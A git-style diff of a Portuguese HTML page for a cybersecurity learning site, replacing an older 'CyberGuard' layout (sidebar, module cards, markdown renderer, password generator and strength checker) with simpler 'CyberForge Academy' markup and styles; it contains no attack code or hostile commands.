@@ -1,2647 +1,346 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>CyberGuard – Aprenda. Defenda. Evolua.</title>
-    <!-- Tailwind CSS CDN -->
-    <script src="https://cdn.tailwindcss.com"></script>
-    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
-    <style>
-        body {
-            font-family: 'Inter', sans-serif;
-            background-color: #0d1117; /* Dark background */
-            color: #c9d1d9; /* Light text color */
-        }
-        /* Custom scrollbar for better aesthetics */
-        ::-webkit-scrollbar {
-            width: 8px;
-            height: 8px;
-        }
-        ::-webkit-scrollbar-track {
-            background: #161b22;
-            border-radius: 10px;
-        }
-        ::-webkit-scrollbar-thumb {
-            background: #30363d;
-            border-radius: 10px;
-        }
-        ::-webkit-scrollbar-thumb:hover {
-            background: #444c56;
-        }
-        .module-content img {
-            max-width: 100%;
-            height: auto;
-            border-radius: 8px;
-            margin-top: 1rem;
-            margin-bottom: 1rem;
-            display: block; /* Ensures image takes its own line */
-            margin-left: auto;
-            margin-right: auto;
-        }
-        .markdown-content h1, .markdown-content h2, .markdown-content h3 {
-            color: #58a6ff; /* Blue headings */
-            margin-top: 1.5rem;
-            margin-bottom: 0.75rem;
-            font-weight: 700;
-        }
-        .markdown-content strong {
-            color: #c9d1d9; /* Lighter strong text */
-        }
-        .markdown-content ul {
-            list-style-type: disc;
-            margin-left: 1.5rem;
-            padding-left: 0.5rem;
-        }
-        .markdown-content ol {
-            list-style-type: decimal;
-            margin-left: 1.5rem;
-            padding-left: 0.5rem;
-        }
-        .markdown-content pre {
-            background-color: #161b22;
-            padding: 1rem;
-            border-radius: 8px;
-            overflow-x: auto;
-            font-family: 'Fira Code', monospace; /* Monospace font for code */
-            color: #e6edf3;
-            white-space: pre-wrap; /* Ensures text wraps within pre */
-            word-wrap: break-word; /* Breaks long words */
-        }
-        .markdown-content blockquote {
-            border-left: 4px solid #30363d;
-            padding-left: 1rem;
-            margin-left: 0;
-            color: #8b949e;
-        }
-        .chat-message {
-            padding: 0.5rem 1rem;
-            border-radius: 1rem;
-            max-width: 80%;
-            margin-bottom: 0.5rem;
-        }
-        .user-message {
-            background-color: #007bff; /* Blue for user */
-            align-self: flex-end;
-            color: white;
-            border-bottom-right-radius: 0;
-        }
-        .ai-message {
-            background-color: #28a745; /* Green for AI */
-            align-self: flex-start;
-            color: white;
-            border-bottom-left-radius: 0;
-        }
-        .quiz-option-button.selected {
-            background-color: #4a90e2; /* A slightly different blue for selected */
-            border: 2px solid #a8d5ff;
-        }
-        .quiz-option-button.correct {
-            background-color: #28a745; /* Green for correct */
-        }
-        .quiz-option-button.incorrect {
-            background-color: #dc3545; /* Red for incorrect */
-        }
-        /* Password strength bar styles */
-        .strength-bar-container {
-            width: 100%;
-            background-color: #30363d;
-            border-radius: 5px;
-            overflow: hidden;
-            margin-top: 1rem;
-        }
-        .strength-bar {
-            height: 20px;
-            width: 0%;
-            background-color: #58a6ff; /* Default blue */
-            border-radius: 5px;
-            transition: width 0.5s ease-in-out, background-color 0.5s ease-in-out;
-        }
-        .strength-bar.weak { background-color: #dc3545; }
-        .strength-bar.medium { background-color: #ffc107; }
-        .strength-bar.strong { background-color: #28a745; }
-        .strength-bar.very-strong { background-color: #007bff; }
-    </style>
+  <meta charset="UTF-8">
+  <title>CyberForge Academy</title>
+  <link rel="stylesheet" href="style.css">
+  <style>
+    body {
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      background: #0a0a0a;
+      color: #f5f5f5;
+      margin: 0;
+      padding: 0;
+      transition: all 0.3s ease;
+    }
+
+    header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      background: #111;
+      padding: 10px 20px;
+    }
+
+    header .logo {
+      height: 50px;
+      margin-right: 15px;
+    }
+
+    header h1 {
+      font-size: 1.8rem;
+      margin: 0;
+      color: #4cafef;
+    }
+
+    .subtitle {
+      font-size: 0.9rem;
+      color: #bbb;
+    }
+
+    main {
+      padding: 20px;
+    }
+
+    .modulos h2 {
+      text-align: center;
+      margin-bottom: 20px;
+      color: #4cafef;
+    }
+
+    .cards {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+      gap: 20px;
+    }
+
+    .card {
+      background: #1c1c1c;
+      border-radius: 10px;
+      padding: 15px;
+      box-shadow: 0 0 10px rgba(0,0,0,0.5);
+      cursor: pointer;
+      transition: transform 0.2s;
+    }
+
+    .card:hover {
+      transform: translateY(-5px);
+    }
+
+    .card h3 {
+      color: #4cafef;
+    }
+
+    .card p {
+      font-size: 1rem;
+      line-height: 1.5;
+    }
+
+    .btn {
+      display: inline-block;
+      margin-top: 10px;
+      padding: 8px 12px;
+      background: #4cafef;
+      color: #000;
+      text-decoration: none;
+      border-radius: 6px;
+      font-weight: bold;
+      transition: all 0.2s;
+    }
+
+    .btn:hover, .btn:focus {
+      background: #2a8cd9;
+      color: #fff;
+    }
+
+    .conteudo {
+      display: none;
+      margin-top: 20px;
+      background: #2a2a2a;
+      padding: 15px;
+      border-radius: 8px;
+      line-height: 1.5;
+    }
+
+    .conteudo h4 {
+      color: #4cafef;
+      font-size: 1.4rem;
+      margin-bottom: 10px;
+    }
+
+    .conteudo h5 {
+      color: #ffd700;
+      margin-top: 15px;
+    }
+
+    .conteudo ul {
+      margin-left: 20px;
+    }
+
+    .conteudo li {
+      margin-bottom: 5px;
+    }
+
+    footer {
+      text-align: center;
+      padding: 15px;
+      background: #111;
+      color: #bbb;
+      margin-top: 20px;
+    }
+
+    /* Modos de acessibilidade */
+    body.daltonico {
+      filter: grayscale(70%);
+    }
+
+    body.alto-contraste {
+      background: #000 !important;
+      color: #ffff00 !important;
+    }
+
+    #acessibilidade {
+      padding: 8px;
+      border-radius: 6px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+  </style>
 </head>
-<body class="flex flex-col min-h-screen">
-    <!-- Main Header -->
-    <header class="bg-gray-900 text-white p-4 shadow-lg flex items-center justify-between" id="mainHeader">
-        <h1 class="text-3xl font-bold text-blue-400">🛡️ CyberGuard</h1>
-        <p class="text-lg text-gray-400 hidden md:block">Aprenda. Defenda. Evolua.</p>
-        <div class="flex items-center space-x-4">
-            <!-- Mobile menu button removed -->
-        </div>
-    </header>
-
-    <!-- Main Content Area -->
-    <div class="flex flex-1 flex-col md:flex-row" id="mainContentArea">
-        <!-- Sidebar Navigation (Always visible) -->
-        <nav id="sidebar" class="bg-gray-800 text-gray-300 w-full md:w-64 p-4 space-y-2 shadow-lg">
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2 text-blue-300 font-semibold" onclick="showModule('home')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M3 12l2-2m0 0l7-7 7 7M5 10v10a1 1 0 001 1h3m10-11l2 2m0 0v10a1 1 0 01-1 1h-3m-6 0a1 1 0 001-1v-4a1 1 0 011-1h2a1 1 0 011 1v4a1 1 0 001 1m-6 0h6"></path></svg>
-                <span>Início</span>
-            </button>
-            <div class="border-t border-gray-700 my-2"></div>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('learn_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 6.253v13m0-13C10.832 5.477 9.246 5 7.5 5S4.168 5.477 3 6.253v13C4.168 18.523 5.754 18 7.5 18s3.332.477 4.5 1.253m0-13C13.168 5.477 14.754 5 16.5 5s3.332.477 4.5 1.253v13C19.832 18.523 18.246 18 16.5 18s-3.332.477-4.5 1.253"></path></svg>
-                <span>Módulo Aprenda</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('attack_techniques_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 10V3L4 14h7v7l9-11h-7z"></path></svg>
-                <span>Como Eles Atacam</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('defense_techniques_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m5.618-4.016A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.002 12.002 0 002.92 12c0 3.072 1.874 5.841 4.75 7.312M12 6.253v13m0-13C10.832 5.477 9.246 5 7.5 5S4.168 5.477 3 6.253v13C4.168 18.523 5.754 18 7.5 18s3.332.477 4.5 1.253"></path></svg>
-                <span>Como se Proteger</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('password_generator_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 7a2 2 0 012 2v5a2 2 0 01-2 2h-5a2 2 0 01-2-2V9a2 2 0 012-2h5z"></path><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M17 9v2a2 2 0 01-2 2H9a2 2 0 01-2-2V9a2 2 0 012-2h6a2 2 0 012 2z"></path><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 12h4"></path></svg>
-                <span>Gerador de Senhas</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('simulate_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 8v4l3 3m6-3a9 9 0 11-18 0 9 9 0 0118 0z"></path></svg>
-                <span>Módulo Simule</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('quiz_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 5H7a2 2 0 00-2 2v12a2 2 0 002 2h10a2 2 0 002-2V7a2 2 0 00-2-2h-2M9 5a2 2 0 002 2h2a2 2 0 002-2M9 5a2 2 0 012-2h2a2 2 0 012 2m-3 7h3m-3 4h3m-6-4h.01M9 16h.01"></path></svg>
-                <span>Quizzes</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('report_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z"></path></svg>
-                <span>Denúncias e Ajuda</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('real_stories_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M17 8h2a2 2 0 012 2v6a2 2 0 01-2 2h-2v4l-4-4H9a1.994 1.994 0 01-1.414-.586m0 0L11 14m-4 4H9m4 2h4M7 16h6m-6 4h4m-6-4H7m6 0H7m6 0h4"></path></svg>
-                <span>Relatos Reais</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('useful_resources_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 20l4-16m4 4l4 4-4 4M6 16l-4-4 4-4"></path></svg>
-                <span>Recursos Úteis</span>
-            </button>
-            <button class="w-full text-left py-3 px-4 rounded-lg hover:bg-gray-700 transition-colors duration-200 flex items-center space-x-2" onclick="showModule('cybertutor_module')">
-                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M8 12h.01M12 12h.01M16 12h.01M21 12c0 4.418-4.03 8-9 8a9.863 9.863 0 01-4.255-.949L3 20l1.395-3.72C3.512 15.042 3 13.574 3 12c0-4.418 4.03-8 9-8s9 3.582 9 8z"></path></svg>
-                <span>CyberTutor (IA)</span>
-            </button>
-        </nav>
-
-        <!-- Module Content Display Area -->
-        <main id="contentArea" class="flex-1 p-6 overflow-y-auto bg-gray-800 rounded-lg shadow-inner m-4 md:m-6">
-            <!-- Content will be loaded here by JavaScript -->
-            <div id="home-content" class="module-content">
-                <h2 class="text-4xl font-bold text-blue-300 mb-6 text-center">Bem-vindo ao CyberGuard!</h2>
-                <p class="text-lg text-gray-300 mb-8 text-center">Sua plataforma completa para aprender, defender e evoluir em cibersegurança.</p>
-
-                <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
-                    <div class="bg-gray-900 p-6 rounded-lg shadow-md hover:shadow-xl transition-shadow duration-300">
-                        <h3 class="text-2xl font-semibold text-blue-400 mb-3">📚 Aulas por Tema</h3>
-                        <p class="text-gray-400">Aprenda com episódios curtos, voz ou texto, sobre ataques e defesas.</p>
-                        <button onclick="showModule('learn_module')" class="mt-4 w-full bg-blue-600 hover:bg-blue-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Explorar Aulas</button>
-                    </div>
-                    <div class="bg-gray-900 p-6 rounded-lg shadow-md hover:shadow-xl transition-shadow duration-300">
-                        <h3 class="text-2xl font-semibold text-red-400 mb-3">🧨 Como Eles Atacam</h3>
-                        <p class="text-gray-400">Entenda as táticas dos cibercriminosos em um ambiente seguro e ético.</p>
-                        <button onclick="showModule('attack_techniques_module')" class="mt-4 w-full bg-red-600 hover:bg-red-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Ver Ataques</button>
-                    </div>
-                    <div class="bg-gray-900 p-6 rounded-lg shadow-md hover:shadow-xl transition-shadow duration-300">
-                        <h3 class="text-2xl font-semibold text-green-400 mb-3">🛡️ Como se Proteger</h3>
-                        <p class="text-gray-400">Tutoriais passo a passo e ferramentas para blindar sua vida digital.</p>
-                        <button onclick="showModule('defense_techniques_module')" class="mt-4 w-full bg-green-600 hover:bg-green-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Aprender Defesas</button>
-                    </div>
-                    <div class="bg-gray-900 p-6 rounded-lg shadow-md hover:shadow-xl transition-shadow duration-300">
-                        <h3 class="text-2xl font-semibold text-purple-400 mb-3">📢 Relatos Reais</h3>
-                        <p class="text-gray-400">Comunidade "Voz Digital": compartilhe e aprenda com experiências reais.</p>
-                        <button onclick="showModule('real_stories_module')" class="mt-4 w-full bg-purple-600 hover:bg-purple-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Ver Relatos</button>
-                    </div>
-                    <div class="bg-gray-900 p-6 rounded-lg shadow-md hover:shadow-xl transition-shadow duration-300">
-                        <h3 class="2xl font-semibold text-teal-400 mb-3">🤖 CyberTutor (IA)</h3>
-                        <p class="text-gray-400">Seu assistente virtual para tirar dúvidas e sugerir conteúdos.</p>
-                        <button onclick="showModule('cybertutor_module')" class="mt-4 w-full bg-teal-600 hover:bg-teal-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Conversar com IA</button>
-                    </div>
-                    <div class="bg-gray-900 p-6 rounded-lg shadow-md hover:shadow-xl transition-shadow duration-300">
-                        <h3 class="text-2xl font-semibold text-yellow-400 mb-3">🏆 Quizzes</h3>
-                        <p class="text-gray-400">Teste seus conhecimentos e ganhe certificados digitais.</p>
-                        <button onclick="showModule('quiz_module')" class="mt-4 w-full bg-yellow-600 hover:bg-yellow-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Fazer Quiz</button>
-                    </div>
-                </div>
-            </div>
-
-            <!-- Module Specific Content Areas -->
-            <div id="learn_module-content" class="module-content hidden"></div>
-            <div id="attack_techniques_module-content" class="module-content hidden"></div>
-            <div id="defense_techniques_module-content" class="module-content hidden"></div>
-            <div id="password_generator_module-content" class="module-content hidden"></div>
-            <div id="quiz_module-content" class="module-content hidden"></div>
-            <div id="report_module-content" class="module-content hidden"></div>
-            <div id="real_stories_module-content" class="module-content hidden"></div>
-            <div id="useful_resources_module-content" class="module-content hidden"></div>
-            <div id="cybertutor_module-content" class="module-content hidden"></div>
-            <div id="simulate_module-content" class="module-content hidden">
-        </main>
+<body>
+  <header>
+    <div style="display:flex; align-items:center;">
+      <img src="https://a2works.com.br/wp-content/uploads/2023/06/o-que-e-seguranca-da-informacao.jpg" alt="Logo CyberForge" class="logo">
+      <div>
+        <h1>CyberForge Academy</h1>
+        <p class="subtitle">Aprenda cibersegurança de forma acessível para todos 🚀</p>
+      </div>
     </div>
-
-    <script>
-        // --- Utility Functions ---
-        function markdownToHtml(markdown) {
-            // Basic Markdown to HTML conversion
-            let html = markdown
-                .replace(/\*\*(.*?)\*\*/g, '<strong>$1</strong>') // Bold
-                .replace(/\*(.*?)\*/g, '<em>$1</em>')     // Italic
-                .replace(/^- (.*)$/gm, '<li>$1</li>')     // List items
-                .replace(/(\n|^)([0-9]+\. )(.*)$/gm, (match, p1, p2, p3) => {
-                    // Handle ordered lists, ensuring new <ol> for first item
-                    if (!p1.includes('<ol>')) {
-                        return `${p1}<ol><li>${p3}</li>`;
-                    }
-                    return `${p1}<li>${p3}</li>`;
-                })
-                .replace(/<\/li>\n<li>/g, '</li><li>') // Fix list items
-                .replace(/<\/ol>\n<ol>/g, '') // Remove redundant ol tags
-                .replace(/(\n|^)([^\n].*?)\n\n/g, '<p>$2</p>') // Paragraphs
-                .replace(/(\n|^)---/g, '<hr>') // Horizontal rule
-                .replace(/`([^`]+)`/g, '<code>$1</code>'); // Inline code
-
-            // Handle blockquotes
-            html = html.replace(/^> (.*)$/gm, '<blockquote><p>$1</p></blockquote>');
-            html = html.replace(/<\/p><\/blockquote>\n<td>blockquote><p>/g, '</p></div><h1><blockquote><p>'); // Merge blockquotes
-
-            // Handle preformatted text (code blocks)
-            html = html.replace(/```([\s\S]*?)```/g, '<pre>$1</pre>');
-
-            // Basic link conversion (for HIBP, VirusTotal, MITRE ATT&CK, Phishing.org)
-            html = html.replace(/https:\/\/(haveibeenpwned\.com|www\.virustotal\.com|attack\.mitre\.org|whois\.domaintools\.com|www\.phishing\.org)/g, '<a href="$&" target="_blank" class="text-blue-400 hover:underline">$&</a>');
-
-
-            // Handle image placeholders (corrected regex for (URL) format)
-            html = html.replace(/\(Image of ([^)]+)\)/g, (match, p1) => {
-                // This will generate a placeholder image URL
-                const width = 600; // Example width
-                const height = 300; // Example height
-                const bgColor = '30363d'; // Dark gray
-                const textColor = 'c9d1d9'; // Light text
-                const text = encodeURIComponent(p1); // Encode the image description
-                return `<img src="https://placehold.co/${width}x${height}/${bgColor}/${textColor}?text=${text}" alt="${p1}" title="${p1}">`;
-            });
-
-
-            return html;
-        }
-
-        function generateStrongPassword(length, includeUppercase, includeLowercase, includeDigits, includeSymbols) {
-            const uppercaseChars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ';
-            const lowercaseChars = 'abcdefghijklmnopqrstuvwxyz';
-            const digitChars = '0123456789';
-            const symbolChars = '!@#$%^&*()-_=+[]{}|;:,.<>?~`';
-
-            let availableChars = '';
-            let password = [];
-
-            if (includeUppercase) {
-                availableChars += uppercaseChars;
-                if (length > 0) {
-                    password.push(uppercaseChars[Math.floor(Math.random() * uppercaseChars.length)]);
-                    length--;
-                }
-            }
-            if (includeLowercase) {
-                availableChars += lowercaseChars;
-                if (length > 0) {
-                    password.push(lowercaseChars[Math.floor(Math.random() * lowercaseChars.length)]);
-                    length--;
-                }
-            }
-            if (includeDigits) {
-                availableChars += digitChars;
-                if (length > 0) {
-                    password.push(digitChars[Math.floor(Math.random() * digitChars.length)]);
-                    length--;
-                }
-            }
-            if (includeSymbols) {
-                availableChars += symbolChars;
-                if (length > 0) {
-                    password.push(symbolChars[Math.floor(Math.random() * symbolChars.length)]);
-                    length--;
-                }
-            }
-
-            if (availableChars.length === 0) {
-                return "Erro: Selecione pelo menos um tipo de caractere.";
-            }
-
-            for (let i = 0; i < length; i++) {
-                password.push(availableChars[Math.floor(Math.random() * availableChars.length)]);
-            }
-
-            // Shuffle the password array to ensure randomness
-            for (let i = password.length - 1; i > 0; i--) {
-                const j = Math.floor(Math.random() * (i + 1));
-                [password[i], password[j]] = [password[j], password[i]];
-            }
-
-            return password.join('');
-        }
-
-        function testPasswordStrength(password) {
-            let score = 0;
-            const length = password.length;
-            const hasUppercase = /[A-Z]/.test(password);
-            const hasLowercase = /[a-z]/.test(password);
-            const hasDigit = /[0-9]/.test(password);
-            const hasSymbol = /[!@#$%^&*()-_=+\[\]{}|;:,.<>?~`]/.test(password);
-
-            if (length >= 8) score += 1;
-            if (length >= 12) score += 1;
-            if (hasUppercase) score += 1;
-            if (hasLowercase) score += 1;
-            if (hasDigit) score += 1;
-            if (hasSymbol) score += 1;
-            if (hasUppercase && hasLowercase && hasDigit && hasSymbol && length >= 16) score += 2; // Bonus for very strong
-
-            let strengthText = "";
-            let strengthClass = ""; // For CSS class
-            let timeToCrack = "";
-
-            if (score <= 2) {
-                strengthText = "Muito Fraca";
-                strengthClass = "weak";
-                timeToCrack = "Instantâneo (segundos)";
-            } else if (score <= 4) {
-                strengthText = "Fraca";
-                strengthClass = "medium";
-                timeToCrack = "Minutos a Horas";
-            } else if (score <= 6) {
-                strengthText = "Média";
-                strengthClass = "medium";
-                timeToCrack = "Dias a Meses";
-            } else if (score <= 7) {
-                strengthText = "Forte";
-                strengthClass = "strong";
-                timeToCrack = "Anos a Décadas";
-            } else {
-                strengthText = "Muito Forte";
-                strengthClass = "very-strong";
-                timeToCrack = "Séculos a Milênios";
-            }
-
-            return {
-                text: `<p class="text-lg">Força: <span class="text-${strengthClass === 'weak' ? 'red' : strengthClass === 'medium' ? 'yellow' : strengthClass === 'strong' ? 'green' : 'blue'}-500 font-bold">${strengthText}</span></p>
-                       <p class="text-lg">Tempo estimado para quebrar: <span class="text-gray-300">${timeToCrack}</span></p>`,
-                score: score,
-                class: strengthClass
-            };
-        }
-
-        // --- Module Rendering Functions ---
-
-        function renderLearnModule() {
-            const module = modulesData.learn_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-blue-400 mb-6">${module.title}</h2>`;
-
-            // Navigation buttons for lessons
-            htmlContent += `
-                <div class="flex justify-between items-center mb-4">
-                    <button id="prevLessonBtn" class="bg-gray-700 hover:bg-gray-600 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Aula Anterior</button>
-                    <span id="lessonTitle" class="text-xl font-semibold text-gray-200"></span>
-                    <button id="nextLessonBtn" class="bg-blue-600 hover:bg-blue-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Próxima Aula</button>
-                </div>
-                <div id="lessonContent" class="bg-gray-900 p-6 rounded-lg shadow-md markdown-content overflow-y-auto max-h-[calc(100vh-250px)]"></div>
-            `;
-            document.getElementById('learn_module-content').innerHTML = htmlContent;
-
-            let currentLessonIndex = 0;
-
-            const loadLesson = (index) => {
-                if (index >= 0 && index < module.lessons.length) {
-                    currentLessonIndex = index;
-                    const lesson = module.lessons[index];
-                    document.getElementById('lessonTitle').textContent = lesson.title;
-
-                    let contentHtml = markdownToHtml(lesson.content);
-                    contentHtml = `<div class="flex items-center justify-between mb-4">
-                                        <h3 class="text-2xl font-semibold text-blue-300">${lesson.title}</h3>
-                                    </div>` + contentHtml;
-
-                    document.getElementById('lessonContent').innerHTML = contentHtml;
-                    document.getElementById('prevLessonBtn').disabled = (currentLessonIndex === 0);
-                    document.getElementById('nextLessonBtn').disabled = (currentLessonIndex === module.lessons.length - 1);
-                    document.getElementById('prevLessonBtn').classList.toggle('opacity-50', currentLessonIndex === 0);
-                    document.getElementById('nextLessonBtn').classList.toggle('opacity-50', currentLessonIndex === module.lessons.length - 1);
-                }
-            };
-
-            document.getElementById('prevLessonBtn').onclick = () => loadLesson(currentLessonIndex - 1);
-            document.getElementById('nextLessonBtn').onclick = () => loadLesson(currentLessonIndex + 1);
-
-            loadLesson(0); // Load the first lesson
-        }
-
-        function renderAttackTechniquesModule() {
-            const module = modulesData.attack_techniques_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-red-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div class="flex justify-between items-center mb-4">
-                    <button id="prevTechniqueBtn" class="bg-gray-700 hover:bg-gray-600 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Técnica Anterior</button>
-                    <span id="techniqueTitle" class="text-xl font-semibold text-gray-200"></span>
-                    <button id="nextTechniqueBtn" class="bg-red-600 hover:bg-red-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Próxima Técnica</button>
-                </div>
-                <div id="techniqueContent" class="bg-gray-900 p-6 rounded-lg shadow-md markdown-content overflow-y-auto max-h-[calc(100vh-250px)]"></div>
-            `;
-            document.getElementById('attack_techniques_module-content').innerHTML = htmlContent;
-
-            let currentTechniqueIndex = 0;
-
-            const loadTechnique = (index) => {
-                if (index >= 0 && index < module.techniques.length) {
-                    currentTechniqueIndex = index;
-                    const technique = module.techniques[index];
-                    document.getElementById('techniqueTitle').textContent = technique.title;
-
-                    let contentHtml = markdownToHtml(technique.content);
-                    contentHtml = `<div class="flex items-center justify-between mb-4">
-                                        <h3 class="text-2xl font-semibold text-red-300">${technique.title}</h3>
-                                    </div>` + contentHtml;
-
-                    document.getElementById('techniqueContent').innerHTML = contentHtml;
-                    document.getElementById('prevTechniqueBtn').disabled = (currentTechniqueIndex === 0);
-                    document.getElementById('nextTechniqueBtn').disabled = (currentTechniqueIndex === module.techniques.length - 1);
-                    document.getElementById('prevTechniqueBtn').classList.toggle('opacity-50', currentTechniqueIndex === 0);
-                    document.getElementById('nextTechniqueBtn').classList.toggle('opacity-50', currentTechniqueIndex === module.techniques.length - 1);
-                }
-            };
-
-            document.getElementById('prevTechniqueBtn').onclick = () => loadTechnique(currentTechniqueIndex - 1);
-            document.getElementById('nextTechniqueBtn').onclick = () => loadTechnique(currentTechniqueIndex + 1);
-
-            loadTechnique(0);
-        }
-
-        function renderDefenseTechniquesModule() {
-            const module = modulesData.defense_techniques_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-green-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div class="flex justify-between items-center mb-4">
-                    <button id="prevDefenseBtn" class="bg-gray-700 hover:bg-gray-600 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Técnica Anterior</button>
-                    <span id="defenseTitle" class="text-xl font-semibold text-gray-200"></span>
-                    <button id="nextDefenseBtn" class="bg-green-600 hover:bg-green-700 text-white font-bold py-2 px-4 rounded-lg transition-colors duration-200">Próxima Técnica</button>
-                </div>
-                <div id="defenseContent" class="bg-gray-900 p-6 rounded-lg shadow-md markdown-content overflow-y-auto max-h-[calc(100vh-250px)]"></div>
-            `;
-            document.getElementById('defense_techniques_module-content').innerHTML = htmlContent;
-
-            let currentDefenseIndex = 0;
-
-            const loadDefense = (index) => {
-                if (index >= 0 && index < module.defenses.length) {
-                    currentDefenseIndex = index;
-                    const defense = module.defenses[index];
-                    document.getElementById('defenseTitle').textContent = defense.title;
-
-                    let contentHtml = markdownToHtml(defense.content);
-                    contentHtml = `<div class="flex items-center justify-between mb-4">
-                                        <h3 class="text-2xl font-semibold text-green-300">${defense.title}</h3>
-                                    </div>` + contentHtml;
-
-                    document.getElementById('defenseContent').innerHTML = contentHtml;
-                    document.getElementById('prevDefenseBtn').disabled = (currentDefenseIndex === 0);
-                    document.getElementById('nextDefenseBtn').disabled = (currentDefenseIndex === module.defenses.length - 1);
-                    document.getElementById('prevDefenseBtn').classList.toggle('opacity-50', currentDefenseIndex === 0);
-                    document.getElementById('nextDefenseBtn').classList.toggle('opacity-50', currentDefenseIndex === module.defenses.length - 1);
-                }
-            };
-
-            document.getElementById('prevDefenseBtn').onclick = () => loadDefense(currentDefenseIndex - 1);
-            document.getElementById('nextDefenseBtn').onclick = () => loadDefense(currentDefenseIndex + 1);
-
-            loadDefense(0);
-        }
-
-        function renderPasswordGeneratorModule() {
-            const module = modulesData.password_generator_module;
-            let htmlContent = `<h2 class="text-3xl font-bold text-blue-400 mb-6">${module.title}</h2>`;
-
-            htmlContent += `
-                <div class="bg-gray-900 p-6 rounded-lg shadow-md space-y-4">
-                    <div class="flex items-center justify-between">
-                        <label for="passwordLength" class="text-lg text-gray-300">Comprimento da Senha:</label>
